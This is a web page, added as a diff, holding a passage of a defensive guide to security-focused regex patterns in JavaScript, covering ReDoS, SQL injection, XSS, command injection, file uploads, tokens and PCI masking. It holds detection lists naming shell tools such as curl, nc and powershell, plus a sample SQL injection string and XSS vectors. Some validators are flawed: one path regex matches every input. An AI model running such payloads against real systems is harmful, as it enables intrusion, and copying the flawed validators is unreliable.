@@ -1,0 +1,1208 @@
+<!DOCTYPE html><html lang="en" class="__variable_37ef13 __variable_6d24ac"><head><meta charSet="utf-8"/><meta name="viewport" content="width=device-width, initial-scale=1"/><link rel="preload" href="/_next/static/media/558ca1a6aa3cb55e-s.p.woff2" as="font" crossorigin="" type="font/woff2"/><link rel="preload" href="/_next/static/media/e4af272ccee01ff0-s.p.woff2" as="font" crossorigin="" type="font/woff2"/><link rel="stylesheet" href="/_next/static/css/bffd2f723d6d5889.css" data-precedence="next"/><link rel="preload" as="script" fetchPriority="low" href="/_next/static/chunks/webpack-61a67e390bb86992.js"/><script src="/_next/static/chunks/f28872f0-59f2bfcc0250cbab.js" async=""></script><script src="/_next/static/chunks/844-4a8b701937110a06.js" async=""></script><script src="/_next/static/chunks/main-app-25d13ef24ca32926.js" async=""></script><script src="/_next/static/chunks/749-27f6405845e9b0aa.js" async=""></script><script src="/_next/static/chunks/235-cb99f9ac1617a058.js" async=""></script><script src="/_next/static/chunks/95-ca63cff632cefcce.js" async=""></script><script src="/_next/static/chunks/app/layout-f1fb92131ff7375c.js" async=""></script><script src="/_next/static/chunks/593-d1e69e0c3fa4d454.js" async=""></script><script src="/_next/static/chunks/app/page-7d639bce45f2fd2a.js" async=""></script><script src="/_next/static/chunks/app/guides/page-11a0d155ffc6c478.js" async=""></script><script src="/_next/static/chunks/app/guides/%5Bslug%5D/page-04667a58b782b451.js" async=""></script><title>Security-Focused Regex Patterns: Preventing Attacks and Data Breaches - Regex Guide | RegexLibrary | RegexLibrary</title><meta name="description" content="Comprehensive guide to using regex patterns for security validation, preventing injection attacks, and implementing secure input sanitization in production applications."/><meta name="author" content="DevTools Network"/><link rel="manifest" href="/site.webmanifest" crossorigin="use-credentials"/><meta name="keywords" content="regex,regular expressions,patterns,validation,javascript,python,php,email validation,phone number,url validation,date format,credit card,security"/><meta name="creator" content="DevTools Network"/><meta name="publisher" content="DevTools Network"/><meta name="robots" content="index, follow"/><meta name="googlebot" content="index, follow, max-video-preview:-1, max-image-preview:large, max-snippet:-1"/><link rel="canonical" href="https://regexlibrary.io/guides/security-regex-patterns/"/><meta property="og:title" content="Security-Focused Regex Patterns: Preventing Attacks and Data Breaches - Regex Guide | RegexLibrary"/><meta property="og:description" content="Comprehensive guide to using regex patterns for security validation, preventing injection attacks, and implementing secure input sanitization in production applications."/><meta property="og:url" content="https://regexlibrary.io/guides/security-regex-patterns/"/><meta property="og:site_name" content="RegexLibrary"/><meta property="og:type" content="article"/><meta name="twitter:card" content="summary_large_image"/><meta name="twitter:site" content="@regexlibrary"/><meta name="twitter:creator" content="@regexlibrary"/><meta name="twitter:title" content="RegexLibrary - 10,000+ Production-Ready Regex Patterns"/><meta name="twitter:description" content="Battle-tested regex patterns with test cases and examples. Used by 47k+ developers."/><meta name="twitter:image" content="https://regexlibrary.io/twitter-image.png"/><link rel="icon" href="/favicon-16x16.png" sizes="16x16" type="image/png"/><link rel="icon" href="/favicon-32x32.png" sizes="32x32" type="image/png"/><link rel="icon" href="/favicon.ico"/><link rel="apple-touch-icon" href="/apple-touch-icon.png" sizes="180x180" type="image/png"/><link rel="icon" href="/android-chrome-192x192.png" sizes="192x192" type="image/png"/><link rel="icon" href="/android-chrome-512x512.png" sizes="512x512" type="image/png"/><meta name="next-size-adjust"/><script src="/_next/static/chunks/polyfills-42372ed130431b0a.js" noModule=""></script></head><body class="font-sans antialiased bg-background text-foreground"><div class="bg-muted border-b"><div class="container mx-auto px-4"><div class="flex items-center justify-between h-10 text-sm"><div class="flex items-center gap-6"><span class="text-muted-foreground">DevTools Network:</span><a href="https://regex-library.pages.dev" class="text-primary font-medium">Regex Library</a><a href="https://cli-vault.pages.dev" class="hover:text-primary">CLI Vault</a><a href="https://error-graph.pages.dev" class="hover:text-primary">Error Graph</a><a href="https://api-compass.pages.dev" class="hover:text-primary">API Compass</a><span class="text-muted-foreground">+5 more</span></div><div class="flex items-center gap-4"><span class="text-muted-foreground">Last updated: 3 min ago</span></div></div></div></div><main class="min-h-screen"><div class="min-h-screen bg-gray-900"><div class="container mx-auto px-4 py-8 max-w-4xl"><article class="prose prose-slate dark:prose-invert max-w-none"><h1 class="scroll-m-20 text-4xl font-bold tracking-tight lg:text-5xl bg-gradient-to-br from-foreground to-foreground/70 bg-clip-text text-transparent">Security-Focused Regex Patterns: Preventing Attacks and Data Breaches</h1><p class="text-xl text-muted-foreground">Comprehensive guide to using regex patterns for security validation, preventing injection attacks, and implementing secure input sanitization in production applications.</p><div><h1>Security-Focused Regex Patterns: Preventing Attacks and Data Breaches</h1>
+
+<p>Regular expressions play a crucial role in application security, serving as both defensive tools for input validation and potential attack vectors when poorly implemented. This comprehensive guide covers security-focused regex patterns, common vulnerabilities, and best practices for implementing secure validation systems.</p>
+
+<h2>Table of Contents</h2>
+<ol>
+<li><a href="#security-fundamentals">Security Fundamentals with Regex</a></li>
+<li><a href="#injection-attack-prevention">Injection Attack Prevention</a></li>
+<li><a href="#input-sanitization-patterns">Input Sanitization Patterns</a></li>
+<li><a href="#authentication-security">Authentication and Authorization Security</a></li>
+<li><a href="#data-validation-patterns">Data Validation Security Patterns</a></li>
+<li><a href="#redos-prevention">ReDoS (Regex Denial of Service) Prevention</a></li>
+<li><a href="#secure-pattern-library">Secure Pattern Library</a></li>
+<li><a href="#security-testing">Security Testing and Validation</a></li>
+<li><a href="#compliance-patterns">Compliance and Privacy Patterns</a></li>
+</ol>
+
+<h2 id="security-fundamentals">Security Fundamentals with Regex</h2>
+
+<h3>The Security Mindset</h3>
+<p>When using regex for security purposes, always follow these principles:</p>
+<ul>
+<li><strong>Whitelist over Blacklist:</strong> Define what is allowed rather than what is forbidden</li>
+<li><strong>Fail Securely:</strong> Default to denial when validation fails</li>
+<li><strong>Defense in Depth:</strong> Use regex as one layer of many security measures</li>
+<li><strong>Least Privilege:</strong> Be as restrictive as possible while maintaining functionality</li>
+</ul>
+
+<h3>Common Security Vulnerabilities with Regex</h3>
+
+<h4>1. ReDoS (Regular Expression Denial of Service)</h4>
+<pre><code>// VULNERABLE: Catastrophic backtracking
+const vulnerablePattern = /^(a+)+$/;
+const maliciousInput = 'a'.repeat(50) + 'b';
+// This will cause exponential backtracking
+
+// SECURE: Linear time complexity
+const securePattern = /^a+$/;</code></pre>
+
+<h4>2. Incomplete Validation</h4>
+<pre><code>// VULNERABLE: Only checks for absence of script tags
+const unsafePattern = /script/i;
+if (!unsafePattern.test(input)) {
+  // False sense of security - many other XSS vectors exist
+}
+
+// SECURE: Whitelist approach
+const safePattern = /^[a-zA-Z0-9\s.,!?-]+$/;
+if (safePattern.test(input)) {
+  // Only allow safe characters
+}</code></pre>
+
+<h4>3. Bypass Through Encoding</h4>
+<pre><code>// VULNERABLE: Can be bypassed with encoding
+const bypassablePattern = /<script>/i;
+// Bypassed by: &lt;script&gt;, %3Cscript%3E, etc.
+
+// SECURE: Decode first, then validate
+function secureValidation(input) {
+  // Decode all common encodings
+  const decoded = decodeURIComponent(
+    input.replace(/&lt;/g, '<')
+         .replace(/&gt;/g, '>')
+         .replace(/&amp;/g, '&')
+         .replace(/&quot;/g, '"')
+         .replace(/&#x27;/g, "'")
+  );
+  
+  // Then apply strict validation
+  return /^[a-zA-Z0-9\s.,!?-]+$/.test(decoded);
+}</code></pre>
+
+<h2 id="injection-attack-prevention">Injection Attack Prevention</h2>
+
+<h3>SQL Injection Prevention</h3>
+<pre><code>class SQLInjectionPrevention {
+  // Detect potential SQL injection patterns
+  static detectSQLInjection(input) {
+    const suspiciousPatterns = [
+      // SQL keywords
+      /\b(union|select|insert|update|delete|drop|create|alter|exec|execute)\b/i,
+      // Comment patterns
+      /(--|\/\*|\*\/|#)/,
+      // String manipulation
+      /(char|ascii|substring|concat)/i,
+      // Time-based injection
+      /(sleep|waitfor|delay)/i,
+      // Boolean-based injection
+      /(\s+(and|or)\s+[\d\w]+\s*=\s*[\d\w]+)/i
+    ];
+    
+    return suspiciousPatterns.some(pattern => pattern.test(input));
+  }
+  
+  // Validate database identifiers (table names, column names)
+  static validateIdentifier(identifier) {
+    // Only alphanumeric and underscore, starting with letter
+    return /^[a-zA-Z][a-zA-Z0-9_]*$/.test(identifier) && identifier.length <= 64;
+  }
+  
+  // Sanitize string for safe SQL usage (still prefer parameterized queries)
+  static sanitizeString(input) {
+    if (typeof input !== 'string') return '';
+    
+    // Remove or escape dangerous characters
+    return input
+      .replace(/'/g, "''")  // Escape single quotes
+      .replace(/\\/g, '\\\\')  // Escape backslashes
+      .replace(/\x00/g, '')  // Remove null bytes
+      .trim();
+  }
+  
+  // Validate numeric input for SQL
+  static validateNumeric(input) {
+    return /^-?\d+(\.\d+)?$/.test(input.toString());
+  }
+}
+
+// Usage example
+const userInput = "'; DROP TABLE users; --";
+if (SQLInjectionPrevention.detectSQLInjection(userInput)) {
+  console.log('Potential SQL injection detected!');
+  // Log the attempt and block the request
+}</code></pre>
+
+<h3>XSS (Cross-Site Scripting) Prevention</h3>
+<pre><code>class XSSPrevention {
+  // Detect potential XSS payloads
+  static detectXSS(input) {
+    const xssPatterns = [
+      // Script tags
+      /<script[^>]*>[\s\S]*?<\/script>/i,
+      // Event handlers
+      /\bon\w+\s*=/i,
+      // JavaScript URLs
+      /javascript:/i,
+      // Data URLs with scripts
+      /data:text\/html/i,
+      // Expression() for CSS
+      /expression\s*\(/i,
+      // Import statements
+      /@import/i,
+      // SVG with scripts
+      /<svg[^>]*on\w+/i
+    ];
+    
+    return xssPatterns.some(pattern => pattern.test(input));
+  }
+  
+  // Validate safe HTML tags (whitelist approach)
+  static validateSafeHTML(input) {
+    // Only allow specific safe tags and attributes
+    const safeTags = /^<\/?(?:p|br|strong|em|u|i|b|span|div|h[1-6])(?:\s+[^>]*)?>$/i;
+    const tagPattern = /<[^>]+>/g;
+    
+    const tags = input.match(tagPattern) || [];
+    return tags.every(tag => safeTags.test(tag));
+  }
+  
+  // Sanitize content for safe display
+  static sanitizeContent(input) {
+    if (typeof input !== 'string') return '';
+    
+    return input
+      .replace(/&/g, '&amp;')
+      .replace(/</g, '&lt;')
+      .replace(/>/g, '&gt;')
+      .replace(/"/g, '&quot;')
+      .replace(/'/g, '&#x27;')
+      .replace(/\//g, '&#x2F;');
+  }
+  
+  // Validate CSS for inline styles
+  static validateCSS(cssText) {
+    const dangerousCSS = [
+      /expression\s*\(/i,
+      /javascript:/i,
+      /vbscript:/i,
+      /data:/i,
+      /@import/i,
+      /behavior:/i
+    ];
+    
+    return !dangerousCSS.some(pattern => pattern.test(cssText));
+  }
+}
+
+// Content Security Policy helper
+class CSPValidator {
+  // Validate CSP directives
+  static validateCSPDirective(directive) {
+    const validDirectives = [
+      'default-src', 'script-src', 'style-src', 'img-src', 'connect-src',
+      'font-src', 'object-src', 'media-src', 'frame-src', 'child-src'
+    ];
+    
+    const directivePattern = new RegExp(
+      `^(${validDirectives.join('|')})\\s+(.+)$`, 'i'
+    );
+    
+    return directivePattern.test(directive);
+  }
+  
+  // Validate CSP source values
+  static validateCSPSource(source) {
+    const validSources = [
+      /^'self'$/,
+      /^'unsafe-inline'$/,
+      /^'unsafe-eval'$/,
+      /^'none'$/,
+      /^https?:\/\/[\w.-]+(?::\d+)?(?:\/.*)?$/,
+      /^\*$/,
+      /^data:$/,
+      /^blob:$/
+    ];
+    
+    return validSources.some(pattern => pattern.test(source));
+  }
+}</code></pre>
+
+<h3>Command Injection Prevention</h3>
+<pre><code>class CommandInjectionPrevention {
+  // Detect command injection attempts
+  static detectCommandInjection(input) {
+    const commandPatterns = [
+      // Command separators
+      /[;&|`$(){}\[\]]/,
+      // Common shell commands
+      /\b(cat|ls|ps|id|whoami|uname|wget|curl|nc|netcat|bash|sh|cmd|powershell)\b/i,
+      // Path traversal
+      /\.\.[\/\\]/,
+      // Environment variables
+      /\$[a-zA-Z_][a-zA-Z0-9_]*/,
+      // Redirection operators
+      /[<>]/
+    ];
+    
+    return commandPatterns.some(pattern => pattern.test(input));
+  }
+  
+  // Validate filename for safe file operations
+  static validateFilename(filename) {
+    // Allow only alphanumeric, underscore, hyphen, and dot
+    return /^[a-zA-Z0-9._-]+$/.test(filename) && 
+           !filename.includes('..') &&
+           filename.length <= 255 &&
+           !filename.startsWith('.');
+  }
+  
+  // Validate path for safe directory operations
+  static validatePath(path) {
+    // Prevent path traversal and restrict to allowed patterns
+    const dangerousPatterns = [
+      /\.\.[\/\\]/,  // Path traversal
+      /^[\/\\]/,     // Absolute paths
+      /[<>|:*?"]/,   // Invalid filename characters
+      /\s*$/         // Trailing spaces
+    ];
+    
+    return !dangerousPatterns.some(pattern => pattern.test(path)) &&
+           path.length <= 4096;
+  }
+}</code></pre>
+
+<h2 id="input-sanitization-patterns">Input Sanitization Patterns</h2>
+
+<h3>User Input Validation</h3>
+<pre><code>class SecureInputValidator {
+  // Username validation (security-focused)
+  static validateUsername(username) {
+    const rules = {
+      pattern: /^[a-zA-Z0-9._-]+$/,  // Only safe characters
+      minLength: 3,
+      maxLength: 30,
+      noConsecutiveSpecial: /^(?!.*[._-]{2})/,  // No consecutive special chars
+      noLeadingTrailingSpecial: /^[a-zA-Z0-9].*[a-zA-Z0-9]$/
+    };
+    
+    return username &&
+           typeof username === 'string' &&
+           username.length >= rules.minLength &&
+           username.length <= rules.maxLength &&
+           rules.pattern.test(username) &&
+           rules.noConsecutiveSpecial.test(username) &&
+           (username.length === 1 || rules.noLeadingTrailingSpecial.test(username));
+  }
+  
+  // Password strength validation
+  static validatePasswordSecurity(password) {
+    const securityRules = {
+      minLength: 12,
+      maxLength: 128,
+      hasUppercase: /[A-Z]/,
+      hasLowercase: /[a-z]/,
+      hasDigit: /\d/,
+      hasSpecial: /[!@#$%^&*()_+\-=\[\]{};':"\\|,.<>\/?]/,
+      noCommonPatterns: [
+        /123456/,
+        /password/i,
+        /qwerty/i,
+        /(..).*\1/  // No repeated patterns
+      ]
+    };
+    
+    if (!password || password.length < securityRules.minLength || 
+        password.length > securityRules.maxLength) {
+      return { valid: false, reason: 'Invalid length' };
+    }
+    
+    const hasUpper = securityRules.hasUppercase.test(password);
+    const hasLower = securityRules.hasLowercase.test(password);
+    const hasDigit = securityRules.hasDigit.test(password);
+    const hasSpecial = securityRules.hasSpecial.test(password);
+    
+    const categoryCount = [hasUpper, hasLower, hasDigit, hasSpecial]
+      .filter(Boolean).length;
+    
+    if (categoryCount < 3) {
+      return { valid: false, reason: 'Insufficient character diversity' };
+    }
+    
+    // Check for common patterns
+    const hasCommonPattern = securityRules.noCommonPatterns
+      .some(pattern => pattern.test(password));
+    
+    if (hasCommonPattern) {
+      return { valid: false, reason: 'Contains common patterns' };
+    }
+    
+    return { valid: true, strength: this.calculatePasswordStrength(password) };
+  }
+  
+  static calculatePasswordStrength(password) {
+    let score = 0;
+    
+    // Length bonus
+    score += Math.min(password.length * 2, 50);
+    
+    // Character diversity
+    if (/[a-z]/.test(password)) score += 10;
+    if (/[A-Z]/.test(password)) score += 10;
+    if (/\d/.test(password)) score += 10;
+    if (/[^\w\s]/.test(password)) score += 15;
+    
+    // Bonus for mixed case within words
+    if (/[a-z].*[A-Z]|[A-Z].*[a-z]/.test(password)) score += 10;
+    
+    // Penalty for repeated characters
+    const repeatedChars = password.match(/(.)\1{2,}/g);
+    if (repeatedChars) score -= repeatedChars.length * 5;
+    
+    return Math.max(0, Math.min(100, score));
+  }
+  
+  // Email validation with security considerations
+  static validateEmailSecurity(email) {
+    // Basic format validation
+    const basicPattern = /^[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}$/;
+    
+    if (!basicPattern.test(email)) {
+      return { valid: false, reason: 'Invalid format' };
+    }
+    
+    const [localPart, domain] = email.split('@');
+    
+    // Security checks
+    const securityIssues = [];
+    
+    // Check for excessive length
+    if (email.length > 254) securityIssues.push('Too long');
+    if (localPart.length > 64) securityIssues.push('Local part too long');
+    
+    // Check for suspicious patterns
+    if (/\+.*\+/.test(localPart)) securityIssues.push('Multiple plus signs');
+    if (/\.{2,}/.test(localPart)) securityIssues.push('Consecutive dots');
+    if (localPart.startsWith('.') || localPart.endsWith('.')) {
+      securityIssues.push('Invalid dot placement');
+    }
+    
+    // Check domain security
+    if (domain.includes('..')) securityIssues.push('Invalid domain format');
+    if (/^\d+\.\d+\.\d+\.\d+$/.test(domain)) {
+      securityIssues.push('IP address not allowed');
+    }
+    
+    return {
+      valid: securityIssues.length === 0,
+      issues: securityIssues,
+      email: email.toLowerCase()
+    };
+  }
+}</code></pre>
+
+<h3>File Upload Security</h3>
+<pre><code>class FileUploadSecurity {
+  // Validate file extension
+  static validateFileExtension(filename, allowedExtensions) {
+    const ext = filename.split('.').pop().toLowerCase();
+    const safeExtensions = allowedExtensions.map(e => e.toLowerCase());
+    
+    // Check against allowed extensions
+    if (!safeExtensions.includes(ext)) {
+      return { valid: false, reason: 'Extension not allowed' };
+    }
+    
+    // Check for double extensions (e.g., .php.jpg)
+    const doubleExtPattern = /\.(php|asp|jsp|js|html|htm|py|pl|cgi)\./i;
+    if (doubleExtPattern.test(filename)) {
+      return { valid: false, reason: 'Double extension detected' };
+    }
+    
+    return { valid: true };
+  }
+  
+  // Validate MIME type
+  static validateMimeType(mimeType, allowedMimes) {
+    const dangerousMimes = [
+      'application/x-php',
+      'application/x-httpd-php',
+      'text/x-php',
+      'application/x-sh',
+      'text/x-shellscript',
+      'application/javascript',
+      'text/html'
+    ];
+    
+    if (dangerousMimes.includes(mimeType.toLowerCase())) {
+      return { valid: false, reason: 'Dangerous MIME type' };
+    }
+    
+    return {
+      valid: allowedMimes.includes(mimeType.toLowerCase()),
+      reason: allowedMimes.includes(mimeType.toLowerCase()) ? 
+        null : 'MIME type not allowed'
+    };
+  }
+  
+  // Generate secure filename
+  static generateSecureFilename(originalName) {
+    // Extract extension
+    const ext = originalName.split('.').pop().toLowerCase();
+    
+    // Generate secure base name
+    const timestamp = Date.now();
+    const random = Math.random().toString(36).substring(2, 15);
+    
+    return `${timestamp}_${random}.${ext}`;
+  }
+  
+  // Validate file size
+  static validateFileSize(size, maxSize) {
+    const maxSizeBytes = maxSize * 1024 * 1024; // Convert MB to bytes
+    
+    return {
+      valid: size <= maxSizeBytes,
+      reason: size <= maxSizeBytes ? null : 'File too large',
+      size: size,
+      maxSize: maxSizeBytes
+    };
+  }
+}</code></pre>
+
+<h2 id="authentication-security">Authentication and Authorization Security</h2>
+
+<h3>Token Validation</h3>
+<pre><code>class TokenSecurity {
+  // Validate JWT token format
+  static validateJWTFormat(token) {
+    // JWT format: header.payload.signature
+    const jwtPattern = /^[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+$/;
+    
+    if (!jwtPattern.test(token)) {
+      return { valid: false, reason: 'Invalid JWT format' };
+    }
+    
+    const parts = token.split('.');
+    
+    // Validate each part is base64url encoded
+    const base64urlPattern = /^[A-Za-z0-9_-]+$/;
+    
+    for (let i = 0; i < parts.length; i++) {
+      if (!base64urlPattern.test(parts[i])) {
+        return { valid: false, reason: `Invalid encoding in part ${i + 1}` };
+      }
+    }
+    
+    return { valid: true };
+  }
+  
+  // Validate API key format
+  static validateAPIKeyFormat(apiKey, expectedFormat = 'standard') {
+    const formats = {
+      standard: /^[a-zA-Z0-9]{32,128}$/,
+      uuid: /^[0-9a-f]{8}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{4}-[0-9a-f]{12}$/i,
+      prefixed: /^[a-z]+_[a-zA-Z0-9]{32,}$/
+    };
+    
+    const pattern = formats[expectedFormat];
+    if (!pattern) {
+      return { valid: false, reason: 'Unknown format specified' };
+    }
+    
+    return {
+      valid: pattern.test(apiKey),
+      reason: pattern.test(apiKey) ? null : 'Invalid API key format'
+    };
+  }
+  
+  // Validate session ID
+  static validateSessionID(sessionId) {
+    // Secure session ID requirements:
+    // - At least 128 bits of entropy
+    // - Alphanumeric + safe special characters
+    // - Not predictable
+    
+    const sessionPattern = /^[a-zA-Z0-9+\/=]{22,}$/; // Base64 with minimum length
+    
+    if (!sessionPattern.test(sessionId)) {
+      return { valid: false, reason: 'Invalid session ID format' };
+    }
+    
+    // Check for insufficient entropy (too many repeated chars)
+    const charCounts = {};
+    for (const char of sessionId) {
+      charCounts[char] = (charCounts[char] || 0) + 1;
+    }
+    
+    const maxRepeats = Math.floor(sessionId.length * 0.3); // Max 30% repetition
+    const hasLowEntropy = Object.values(charCounts)
+      .some(count => count > maxRepeats);
+    
+    if (hasLowEntropy) {
+      return { valid: false, reason: 'Insufficient entropy' };
+    }
+    
+    return { valid: true };
+  }
+}
+
+// Rate limiting patterns
+class RateLimitingSecurity {
+  // Validate rate limiting headers
+  static validateRateLimitHeaders(headers) {
+    const requiredHeaders = {
+      'x-rate-limit-limit': /^\d+$/,
+      'x-rate-limit-remaining': /^\d+$/,
+      'x-rate-limit-reset': /^\d+$/
+    };
+    
+    const results = {};
+    
+    for (const [header, pattern] of Object.entries(requiredHeaders)) {
+      const value = headers[header];
+      results[header] = {
+        present: !!value,
+        valid: value ? pattern.test(value) : false
+      };
+    }
+    
+    return results;
+  }
+  
+  // Generate secure rate limiting key
+  static generateRateLimitKey(ip, userId = null, endpoint = null) {
+    // Validate IP address
+    const ipv4Pattern = /^((25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)\.){3}(25[0-5]|2[0-4][0-9]|[01]?[0-9][0-9]?)$/;
+    const ipv6Pattern = /^([0-9a-fA-F]{1,4}:){7}[0-9a-fA-F]{1,4}$/;
+    
+    if (!ipv4Pattern.test(ip) && !ipv6Pattern.test(ip)) {
+      throw new Error('Invalid IP address format');
+    }
+    
+    let key = `rate_limit:${ip}`;
+    
+    if (userId) {
+      if (!/^[a-zA-Z0-9_-]+$/.test(userId)) {
+        throw new Error('Invalid user ID format');
+      }
+      key += `:user:${userId}`;
+    }
+    
+    if (endpoint) {
+      if (!/^\/[a-zA-Z0-9\/_-]*$/.test(endpoint)) {
+        throw new Error('Invalid endpoint format');
+      }
+      key += `:endpoint:${endpoint.replace(/\//g, '_')}`;
+    }
+    
+    return key;
+  }
+}</code></pre>
+
+<h2 id="data-validation-patterns">Data Validation Security Patterns</h2>
+
+<h3>Financial Data Security</h3>
+<pre><code>class FinancialDataSecurity {
+  // Validate credit card number (with security considerations)
+  static validateCreditCard(cardNumber) {
+    // Remove spaces and hyphens
+    const cleaned = cardNumber.replace(/[\s-]/g, '');
+    
+    // Check basic format
+    if (!/^\d{13,19}$/.test(cleaned)) {
+      return { valid: false, reason: 'Invalid format' };
+    }
+    
+    // Luhn algorithm validation
+    const luhnValid = this.luhnCheck(cleaned);
+    
+    if (!luhnValid) {
+      return { valid: false, reason: 'Invalid card number' };
+    }
+    
+    // Detect card type for additional validation
+    const cardType = this.detectCardType(cleaned);
+    
+    return {
+      valid: true,
+      cardType: cardType,
+      maskedNumber: this.maskCardNumber(cleaned)
+    };
+  }
+  
+  static luhnCheck(cardNumber) {
+    let sum = 0;
+    let alternate = false;
+    
+    for (let i = cardNumber.length - 1; i >= 0; i--) {
+      let n = parseInt(cardNumber.charAt(i), 10);
+      
+      if (alternate) {
+        n *= 2;
+        if (n > 9) {
+          n = (n % 10) + 1;
+        }
+      }
+      
+      sum += n;
+      alternate = !alternate;
+    }
+    
+    return sum % 10 === 0;
+  }
+  
+  static detectCardType(cardNumber) {
+    const cardTypes = {
+      visa: /^4[0-9]{12}(?:[0-9]{3})?$/,
+      mastercard: /^5[1-5][0-9]{14}$/,
+      amex: /^3[47][0-9]{13}$/,
+      discover: /^6(?:011|5[0-9]{2})[0-9]{12}$/
+    };
+    
+    for (const [type, pattern] of Object.entries(cardTypes)) {
+      if (pattern.test(cardNumber)) {
+        return type;
+      }
+    }
+    
+    return 'unknown';
+  }
+  
+  static maskCardNumber(cardNumber) {
+    // Show only last 4 digits
+    return '**** **** **** ' + cardNumber.slice(-4);
+  }
+  
+  // Validate bank account number
+  static validateBankAccount(accountNumber, routingNumber) {
+    // Account number validation
+    const accountPattern = /^\d{8,17}$/;
+    if (!accountPattern.test(accountNumber)) {
+      return { valid: false, reason: 'Invalid account number format' };
+    }
+    
+    // Routing number validation (US)
+    const routingPattern = /^\d{9}$/;
+    if (!routingPattern.test(routingNumber)) {
+      return { valid: false, reason: 'Invalid routing number format' };
+    }
+    
+    // Routing number checksum validation
+    const routingValid = this.validateRoutingNumber(routingNumber);
+    if (!routingValid) {
+      return { valid: false, reason: 'Invalid routing number checksum' };
+    }
+    
+    return {
+      valid: true,
+      maskedAccount: this.maskAccountNumber(accountNumber)
+    };
+  }
+  
+  static validateRoutingNumber(routingNumber) {
+    const weights = [3, 7, 1, 3, 7, 1, 3, 7, 1];
+    let sum = 0;
+    
+    for (let i = 0; i < 9; i++) {
+      sum += parseInt(routingNumber.charAt(i)) * weights[i];
+    }
+    
+    return sum % 10 === 0;
+  }
+  
+  static maskAccountNumber(accountNumber) {
+    return '*'.repeat(accountNumber.length - 4) + accountNumber.slice(-4);
+  }
+}
+
+// PCI DSS compliance patterns
+class PCIComplianceSecurity {
+  // Detect credit card numbers in text
+  static detectCreditCardNumbers(text) {
+    const cardPatterns = [
+      /\b4[0-9]{12}(?:[0-9]{3})?\b/g,        // Visa
+      /\b5[1-5][0-9]{14}\b/g,                // MasterCard
+      /\b3[47][0-9]{13}\b/g,                 // American Express
+      /\b6(?:011|5[0-9]{2})[0-9]{12}\b/g     // Discover
+    ];
+    
+    const foundNumbers = [];
+    
+    for (const pattern of cardPatterns) {
+      const matches = text.match(pattern);
+      if (matches) {
+        foundNumbers.push(...matches);
+      }
+    }
+    
+    return foundNumbers;
+  }
+  
+  // Mask sensitive data in logs
+  static maskSensitiveData(logText) {
+    // Credit card numbers
+    logText = logText.replace(
+      /\b(?:4[0-9]{12}(?:[0-9]{3})?|5[1-5][0-9]{14}|3[47][0-9]{13}|6(?:011|5[0-9]{2})[0-9]{12})\b/g,
+      '[REDACTED-CARD]'
+    );
+    
+    // SSN
+    logText = logText.replace(
+      /\b\d{3}-\d{2}-\d{4}\b/g,
+      '[REDACTED-SSN]'
+    );
+    
+    // Email addresses
+    logText = logText.replace(
+      /\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Z|a-z]{2,}\b/g,
+      '[REDACTED-EMAIL]'
+    );
+    
+    return logText;
+  }
+}</code></pre>
+
+<h2 id="redos-prevention">ReDoS (Regex Denial of Service) Prevention</h2>
+
+<h3>Safe Pattern Design</h3>
+<pre><code>class ReDoSPrevention {
+  // Identify potentially dangerous patterns
+  static identifyDangerousPatterns(pattern) {
+    const dangerousPatterns = [
+      // Nested quantifiers
+      /\([^)]*\+[^)]*\)\+/,
+      /\([^)]*\*[^)]*\)\*/,
+      
+      // Alternation with overlap
+      /\([^)]*\|[^)]*\)\*/,
+      /\([^)]*\|[^)]*\)\+/,
+      
+      // Catastrophic backtracking patterns
+      /\([^)]*\+[^)]*\)\*/,
+      /\(.*\)\*/,
+      /\(.*\)\+/
+    ];
+    
+    const foundIssues = [];
+    
+    dangerousPatterns.forEach((dangerousPattern, index) => {
+      if (dangerousPattern.test(pattern)) {
+        foundIssues.push({
+          type: 'potential_redos',
+          pattern: dangerousPattern.toString(),
+          severity: 'high'
+        });
+      }
+    });
+    
+    return foundIssues;
+  }
+  
+  // Convert dangerous patterns to safe alternatives
+  static makeSafePattern(pattern) {
+    // Replace nested quantifiers with possessive or atomic groups
+    let safePattern = pattern;
+    
+    // Convert (x+)+ to (?>x+)+ where supported, or use alternatives
+    safePattern = safePattern.replace(/\(([^)]+)\+\)\+/g, '(?:$1)+');
+    safePattern = safePattern.replace(/\(([^)]+)\*\)\*/g, '(?:$1)*');
+    
+    // Convert alternation with quantifiers
+    safePattern = safePattern.replace(/\(([^|]+)\|([^)]+)\)\*/g, '(?:(?:$1)|(?:$2))*');
+    
+    return safePattern;
+  }
+  
+  // Test pattern for ReDoS vulnerability
+  static testForReDoS(pattern, timeout = 1000) {
+    const testInputs = [
+      'a'.repeat(50) + 'X',
+      'a'.repeat(100) + 'X',
+      'aaa'.repeat(20) + 'X',
+      'ab'.repeat(25) + 'X'
+    ];
+    
+    const results = [];
+    
+    testInputs.forEach(input => {
+      const start = Date.now();
+      
+      try {
+        const regex = new RegExp(pattern);
+        const result = regex.test(input);
+        const duration = Date.now() - start;
+        
+        results.push({
+          input: input.length > 20 ? input.substring(0, 20) + '...' : input,
+          duration,
+          result,
+          suspicious: duration > timeout
+        });
+        
+      } catch (error) {
+        results.push({
+          input: input.length > 20 ? input.substring(0, 20) + '...' : input,
+          error: error.message,
+          suspicious: true
+        });
+      }
+    });
+    
+    return results;
+  }
+}</code></pre>
+
+<h2 id="secure-pattern-library">Secure Pattern Library</h2>
+
+<h3>Production-Ready Secure Patterns</h3>
+<pre><code>const SecurePatterns = {
+  // User input patterns
+  username: /^[a-zA-Z0-9._-]{3,30}$/,
+  email: /^[a-zA-Z0-9.!#$%&'*+\/=?^_`{|}~-]+@[a-zA-Z0-9](?:[a-zA-Z0-9-]{0,61}[a-zA-Z0-9])?(?:\.[a-zA-Z0-9](?:[a-zA-Z0-9-]{0,61}[a-zA-Z0-9])?)*$/,
+  phoneUS: /^\+?1?[-\s]?\(?[2-9]\d{2}\)?[-\s]?\d{3}[-\s]?\d{4}$/,
+  
+  // Secure identifiers
+  uuid: /^[0-9a-f]{8}-[0-9a-f]{4}-[1-5][0-9a-f]{3}-[89ab][0-9a-f]{3}-[0-9a-f]{12}$/i,
+  apiKey: /^[a-zA-Z0-9]{32,128}$/,
+  sessionId: /^[a-zA-Z0-9+\/=]{22,}$/,
+  
+  // Content security
+  safeHTML: /^[\w\s.,!?;:()\[\]{}"'-]+$/,
